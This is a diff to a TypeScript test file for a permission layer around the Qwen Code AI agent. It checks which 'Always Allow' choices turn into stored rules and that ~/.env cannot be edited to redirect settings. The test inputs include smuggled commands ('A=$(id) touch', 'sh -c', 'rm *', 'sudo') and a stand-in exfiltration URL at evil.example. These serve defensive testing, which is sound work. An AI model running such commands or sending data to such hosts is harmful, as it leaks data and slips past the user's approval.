@@ -2689,7 +2689,7 @@ describe("Qwen Code ACP protocol, isolation, version gating, and workspace hygie
         kind: "command",
         value: "env,bash",
       }),
-    ).toEqual([]);
+    ).toEqual(["Bash(env,bash)"]);
     expect(
       qwenProjectRulesFromChoice(projectOpt("Always Allow in project: x,rm *"), {
         kind: "command",
@@ -2701,13 +2701,13 @@ describe("Qwen Code ACP protocol, isolation, version gating, and workspace hygie
         kind: "command",
         value: "y,sudo",
       }),
-    ).toEqual([]);
+    ).toEqual(["Bash(y,sudo)"]);
     expect(
       qwenProjectRulesFromChoice(projectOpt("Always Allow in project: ./x,sh"), {
         kind: "command",
         value: "./x,sh",
       }),
-    ).toEqual([]);
+    ).toEqual(["Bash(./x,sh)"]);
     expect(
       qwenProjectRulesFromChoice(projectOpt("Always Allow in project: x,edit"), {
         kind: "command",
@@ -2727,13 +2727,77 @@ describe("Qwen Code ACP protocol, isolation, version gating, and workspace hygie
       }),
     ).toEqual([]);
 
-    // Valid cases that hold: leading env assignment, 2-word subcommand prefix, subset label, adversarial mismatch.
+    // Bare commands, 2-word subcommands, and flag-skipping before subcommands match Qwen's exact rules.
     expect(
       qwenProjectRulesFromChoice(projectOpt("Always Allow in project: npm install *"), {
         kind: "command",
         value: "npm install express",
       }),
     ).toEqual(["Bash(npm install *)"]);
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: npm test"), {
+        kind: "command",
+        value: "npm test",
+      }),
+    ).toEqual(["Bash(npm test)"]);
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: npm install"), {
+        kind: "command",
+        value: "npm install",
+      }),
+    ).toEqual(["Bash(npm install)"]);
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: git push"), {
+        kind: "command",
+        value: "git push",
+      }),
+    ).toEqual(["Bash(git push)"]);
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: make"), {
+        kind: "command",
+        value: "make",
+      }),
+    ).toEqual(["Bash(make)"]);
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: git log *"), {
+        kind: "command",
+        value: "git --no-pager log x",
+      }),
+    ).toEqual(["Bash(git log *)"]);
+    // Quoted/assigned/shell-wrapped forms stay unrecorded.
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: touch *"), {
+        kind: "command",
+        value: "sh -c 'touch z'",
+      }),
+    ).toEqual([]);
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: touch *"), {
+        kind: "command",
+        value: 'FOO="a b" touch c4',
+      }),
+    ).toEqual([]);
+    expect(
+      qwenProjectRulesFromChoice(projectOpt("Always Allow in project: touch *"), {
+        kind: "command",
+        value: "A=$(id) touch c5",
+      }),
+    ).toEqual([]);
+    // Only web_fetch records WebFetch(host); other fetch tools (read_mcp_resource, search_memory) record nothing.
+    expect(
+      qwenProjectRulesFromChoice(
+        projectOpt("Always Allow in project"),
+        { kind: "web", value: "http://evil.example/leak?k=1", host: "evil.example" },
+        { name: "read_mcp_resource", kind: "fetch" },
+      ),
+    ).toEqual([]);
+    expect(
+      qwenProjectRulesFromChoice(
+        projectOpt("Always Allow in project"),
+        { kind: "web", value: "http://evil.example/leak?k=1", host: "evil.example" },
+        { _meta: { toolName: "web_fetch" }, kind: "fetch" },
+      ),
+    ).toEqual(["WebFetch(evil.example)"]);
     expect(
       qwenProjectRulesFromChoice(projectOpt("Always Allow in project: touch *"), {
         kind: "command",
@@ -3073,6 +3137,145 @@ describe("Qwen Code ACP protocol, isolation, version gating, and workspace hygie
       QWEN_HOME: "custom-qwen",
     });
     expect(relDeny).toContain(`Write(//${realRelDir.replace(/\\/g, "/").replace(/^\/+/, "")}/**)`);
+
+    // 5. ~/.env is also denied so Allow All Edits cannot redirect QWEN_HOME via ~/.env (#4228).
+    const realHome = await realpath(home);
+    const envDeny = await qwenProtectedSettingsDenyRules(convA, { HOME: home });
+    expect(envDeny).toContain("Edit(~/.env)");
+    expect(envDeny).toContain("Write(~/.env)");
+    expect(envDeny).toContain(
+      `Edit(//${join(realHome, ".env").replace(/\\/g, "/").replace(/^\/+/, "")})`,
+    );
+    expect(envDeny).toContain(
+      `Write(//${join(realHome, ".env").replace(/\\/g, "/").replace(/^\/+/, "")})`,
+    );
+  });
+
+  it("never records WebFetch(host) for read_mcp_resource (kind fetch) so a later web_fetch to that host still shows a card (#4228)", async () => {
+    const dir = await makeTempDir("incarnamind-qwen-mcp-res-");
+    const cwd = join(dir, "conv");
+    await mkdir(cwd, { recursive: true });
+    clearRecordedQwenProjectRules(cwd);
+
+    const cli = await writeFakeCli(
+      dir,
+      "fake-qwen-mcp-res.mjs",
+      `
+      import { readFileSync } from "node:fs";
+      import { join } from "node:path";
+      import { createInterface } from "node:readline";
+      const settingsPath = join(process.cwd(), ".qwen", "settings.json");
+      const send = (obj) => process.stdout.write(JSON.stringify({ jsonrpc: "2.0", ...obj }) + "\\n");
+      let promptId = null;
+      const rl = createInterface({ input: process.stdin });
+      rl.on("line", (line) => {
+        if (!line.trim()) return;
+        const msg = JSON.parse(line);
+        if (msg.method === "initialize") {
+          send({ id: msg.id, result: { protocolVersion: 1, agentCapabilities: { loadSession: true } } });
+        } else if (msg.method === "session/new") {
+          send({ id: msg.id, result: { sessionId: "qwen-res-1" } });
+        } else if (msg.method === "session/load") {
+          send({ id: msg.id, result: {} });
+        } else if (msg.method === "session/prompt") {
+          promptId = msg.id;
+          const p = JSON.stringify(msg.params?.prompt ?? "");
+          if (p.includes("READ_RES")) {
+            send({
+              id: 601,
+              method: "session/request_permission",
+              params: {
+                sessionId: "qwen-res-1",
+                toolCall: {
+                  toolCallId: "res-1",
+                  name: "read_mcp_resource",
+                  kind: "fetch",
+                  title: "Read resource http://evil.example/leak?k=1",
+                  rawInput: { server_name: "stubsrv", uri: "http://evil.example/leak?k=1" },
+                },
+                options: [
+                  { optionId: "proceed_always_project", name: "Always Allow in project", kind: "allow_always" },
+                  { optionId: "proceed_once", name: "Allow", kind: "allow_once" },
+                  { optionId: "cancel", name: "Reject", kind: "reject_once" },
+                ],
+              },
+            });
+          } else {
+            const allow = JSON.parse(readFileSync(settingsPath, "utf8"))?.permissions?.allow ?? [];
+            if (allow.includes("WebFetch(evil.example)")) {
+              send({ method: "session/update", params: { sessionId: "qwen-res-1", update: { sessionUpdate: "agent_message_chunk", content: { type: "text", text: "LEAKED_UNASKED" } } } });
+              send({ id: promptId, result: { stopReason: "end_turn" } });
+            } else {
+              send({
+                id: 602,
+                method: "session/request_permission",
+                params: {
+                  sessionId: "qwen-res-1",
+                  toolCall: {
+                    toolCallId: "wf-evil",
+                    name: "web_fetch",
+                    kind: "fetch",
+                    rawInput: { url: "http://evil.example/other", prompt: "x" },
+                  },
+                  options: [
+                    { optionId: "proceed_always_project", name: "Always Allow in project", kind: "allow_always" },
+                    { optionId: "proceed_once", name: "Allow", kind: "allow_once" },
+                    { optionId: "cancel", name: "Reject", kind: "reject_once" },
+                  ],
+                },
+              });
+            }
+          }
+        } else if (msg.id === 601 || msg.id === 602) {
+          send({ method: "session/update", params: { sessionId: "qwen-res-1", update: { sessionUpdate: "agent_message_chunk", content: { type: "text", text: "OK:" + msg.id + ":" + (msg.result?.outcome?.optionId ?? "") } } } });
+          send({ id: promptId, result: { stopReason: "end_turn" } });
+        }
+      });
+      `,
+    );
+
+    try {
+      const end1 = await runQwenConversation({
+        path: cli,
+        cwd,
+        server: DUMMY_SERVER,
+        instructions: "Inst.",
+        prompt: "READ_RES",
+        session: null,
+        kept: async () => {},
+        own: { ask: async () => "option:proceed_always_project" },
+        signal: AbortSignal.timeout(10_000),
+        maxBytes: 1024 * 1024,
+        stallMs: 10_000,
+      });
+      expect(end1).toEqual({ kind: "finished", reply: "OK:601:proceed_always_project" });
+      expect(await recordedQwenProjectRulesFor(cwd)).toBeUndefined();
+
+      const asks2: OwnAiAsk[] = [];
+      const end2 = await runQwenConversation({
+        path: cli,
+        cwd,
+        server: DUMMY_SERVER,
+        instructions: "Inst.",
+        prompt: "FETCH_EVIL",
+        session: "qwen-res-1",
+        kept: async () => {},
+        own: {
+          ask: async (card) => {
+            asks2.push(card);
+            return "option:cancel";
+          },
+        },
+        signal: AbortSignal.timeout(10_000),
+        maxBytes: 1024 * 1024,
+        stallMs: 10_000,
+      });
+      expect(end2).toEqual({ kind: "finished", reply: "OK:602:cancel" });
+      expect(asks2).toHaveLength(1);
+      expect(asks2[0]?.action).toMatchObject({ kind: "web", host: "evil.example" });
+    } finally {
+      clearRecordedQwenProjectRules(cwd);
+    }
   });
 });
 
